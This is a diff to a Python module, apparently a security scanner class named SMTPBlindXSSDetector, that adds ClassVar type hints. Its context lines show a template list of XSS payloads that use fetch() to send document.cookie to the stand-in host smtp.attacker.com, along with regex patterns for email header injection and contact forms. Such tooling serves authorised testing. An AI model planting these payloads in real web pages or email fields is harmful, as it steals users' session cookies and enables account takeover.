@@ -9,7 +9,7 @@ Detects and exploits XSS via email/Smtp channels:
 """
 
 import re
-from typing import Dict, List
+from typing import ClassVar, Dict, List
 from dataclasses import dataclass
 from enum import Enum
 
@@ -40,7 +40,7 @@ class SMTPBlindXSSDetector:
     """
 
     # SMTP exfiltration payload templates
-    SMTP_PAYLOADS = {
+    SMTP_PAYLOADS: ClassVar = {
         SMTPExfiltrationMethod.EMAIL_BODY: [
             "<script>document.body.innerHTML='<img src=x onerror=\"fetch(\\\"https://smtp.attacker.com/?c=\\\"+btoa(document.cookie))\\\">'</script>",
             "<img src=x onerror=\"fetch('https://smtp.attacker.com/?c='+btoa(document.cookie))\">",
@@ -67,7 +67,7 @@ class SMTPBlindXSSDetector:
     }
 
     # Email injection patterns
-    EMAIL_INJECTION_PATTERNS = [
+    EMAIL_INJECTION_PATTERNS: ClassVar = [
         r'\r\n.*(?:To|Cc|Bcc|Subject|From|Reply-To)\s*:',
         r'\n.*(?:To|Cc|Bcc|Subject|From|Reply-To)\s*:',
         r'Content-Type\s*:',
@@ -76,7 +76,7 @@ class SMTPBlindXSSDetector:
     ]
 
     # Email form detection patterns
-    EMAIL_FORM_PATTERNS = [
+    EMAIL_FORM_PATTERNS: ClassVar = [
         r'<form[^>]*(?:contact|email|mail|message|feedback|support)[^>]*>',
         r'<input[^>]*(?:email|mail|message|contact|feedback)[^>]*>',
         r'type\s*=\s*["\']email["\']',
